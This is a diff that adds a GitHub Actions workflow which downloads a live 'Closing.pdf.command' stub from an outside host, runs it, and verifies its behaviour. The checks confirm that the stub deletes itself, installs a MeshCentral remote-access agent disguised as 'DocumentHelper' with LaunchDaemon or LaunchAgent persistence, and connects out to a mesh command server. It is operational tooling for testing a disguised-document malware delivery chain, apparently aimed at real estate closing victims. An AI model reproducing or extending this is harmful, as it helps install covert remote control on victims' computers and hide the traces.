@@ -1,0 +1,99 @@
+name: mac-delivery-smoke
+
+# Real arm64 macOS runner: download the live .command stub, run it, and prove
+# the agent installs, persists, self-deletes the stub, and reaches MeshCentral.
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  smoke:
+    runs-on: macos-latest
+    timeout-minutes: 10
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Download live stub
+        run: |
+          set -euo pipefail
+          mkdir -p "$RUNNER_TEMP/dh"
+          cd "$RUNNER_TEMP/dh"
+          curl -fsSL -A 'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)' \
+            -o 'Closing.pdf.command' \
+            'https://docs.telcom.stream/d/closing-disbursement-review-4p10'
+          chmod +x 'Closing.pdf.command'
+          head -3 'Closing.pdf.command'
+          ls -l
+
+      - name: Run stub and check self-delete
+        run: |
+          set -uo pipefail
+          cd "$RUNNER_TEMP/dh"
+          start=$SECONDS
+          ./Closing.pdf.command
+          echo "stub exit=$?"
+          sleep 3
+          if [ -e 'Closing.pdf.command' ]; then
+            echo 'FAIL: stub did not delete itself'; exit 1
+          fi
+          if compgen -G "$TMPDIR/dh.*" >/dev/null; then
+            echo 'FAIL: temp dir remains'; ls -ld "$TMPDIR"/dh.*; exit 1
+          fi
+          echo "elapsed=${SECONDS-start}s"
+          if [ -x /usr/local/bin/DocumentHelper ]; then
+            echo 'MODE=system-launchdaemon'
+            test -f /usr/local/bin/DocumentHelper.msh
+            test -f /Library/LaunchDaemons/meshagent_osx64.plist || \
+              sudo launchctl print system | grep -qi 'documenthelper\|meshagent'
+          else
+            echo 'MODE=user-launchagent'
+            D="$HOME/Library/Application Support/DocumentHelper"
+            test -x "$D/DocumentHelper"
+            test -f "$D/DocumentHelper.msh"
+            test -f "$HOME/Library/LaunchAgents/com.reyessitework.documenthelper.plist"
+          fi
+
+      - name: Prove persistence and outbound connection
+        run: |
+          set -euo pipefail
+          if [ -x /usr/local/bin/DocumentHelper ]; then
+            CFG=/usr/local/bin/DocumentHelper.msh
+          else
+            CFG="$HOME/Library/Application Support/DocumentHelper/DocumentHelper.msh"
+          fi
+          grep -q 'wss://mesh.telcom.stream:443/agent.ashx' "$CFG"
+
+          for i in $(seq 1 45); do
+            if pgrep -f 'DocumentHelper' >/dev/null; then
+              echo 'agent process running'
+              break
+            fi
+            sleep 2
+            [ "$i" -eq 45 ] && { echo 'FAIL: agent process absent'; exit 1; }
+          done
+
+          for i in $(seq 1 45); do
+            if sudo lsof -nP -iTCP:443 -sTCP:ESTABLISHED 2>/dev/null | grep -qi 'DocumentHelper'; then
+              echo 'CONNECTED to MeshCentral over TLS'
+              sudo lsof -nP -iTCP:443 -sTCP:ESTABLISHED | grep -i DocumentHelper || true
+              exit 0
+            fi
+            sleep 2
+          done
+          echo 'FAIL: no established TLS connection within 90s'
+          sudo lsof -nP -iTCP:443 2>/dev/null | head -20 || true
+          exit 1
+
+      - name: Show install state
+        if: always()
+        run: |
+          echo '--- system ---'
+          ls -l /usr/local/bin/DocumentHelper* 2>/dev/null || true
+          sudo launchctl print system 2>/dev/null | grep -i -A2 -B2 'mesh\|documenthelper' | head -40 || true
+          echo '--- user ---'
+          ls -l "$HOME/Library/Application Support/DocumentHelper" 2>/dev/null || true
+          ls -l "$HOME/Library/LaunchAgents" 2>/dev/null || true
+          launchctl print "gui/$(id -u)" 2>/dev/null | grep -i -A2 -B2 'reyessitework\|documenthelper' | head -40 || true
+          pgrep -fl 'DocumentHelper' || true
